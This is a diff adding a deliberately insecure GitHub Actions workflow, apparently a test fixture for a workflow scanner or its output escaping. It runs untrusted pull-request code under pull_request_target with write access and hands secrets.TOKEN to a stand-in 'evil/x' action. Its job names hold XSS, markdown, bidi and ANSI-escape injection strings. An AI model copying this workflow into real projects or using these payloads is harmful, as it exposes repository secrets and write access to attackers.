@@ -1,0 +1,14 @@
+on: pull_request_target
+permissions: {contents: write}
+jobs:
+  "`|</code><img src=x onerror=alert(1)> ``` $`x`$":
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with: {ref: "${{ github.event.pull_request.head.sha }}"}
+      - run: make
+  "@ravindra-RKB [click](https://example.com) www.example.com a@example.com #1":
+    runs-on: ubuntu-latest
+    steps:
+      - uses: "evil/x@`|<b>**@ravindra-RKB\n## fake\r\n| a | b |\u2028\u202Etxt\e[31m\\"
+        with: {t: "${{ secrets.TOKEN }}"}
